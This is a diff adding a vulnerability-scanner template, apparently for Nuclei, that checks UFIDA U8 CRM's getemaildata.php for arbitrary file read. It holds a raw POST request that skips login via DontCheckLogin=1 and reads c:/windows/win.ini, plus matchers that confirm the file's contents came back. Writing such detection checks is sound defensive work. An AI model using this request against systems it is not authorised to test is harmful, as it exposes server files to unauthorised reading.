@@ -1,0 +1,25 @@
+id: yonyou-u8-crm-lfi
+info:
+  name: UFIDA U8 CRM getemaildata.php - Arbitrary File Read
+  severity: high
+  tags:
+  - yonyou
+  - u8-crm
+  - lfi
+  - vuln
+requests:
+- raw:
+  - 'POST /ajax/getemaildata.php?DontCheckLogin=1&filePath=c:/windows/win.ini HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/json
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code_1 == 200
+    - contains(body_1,"bit app support") && contains(body_1,"extensions") && contains(body_1,"fonts")
+    condition: and
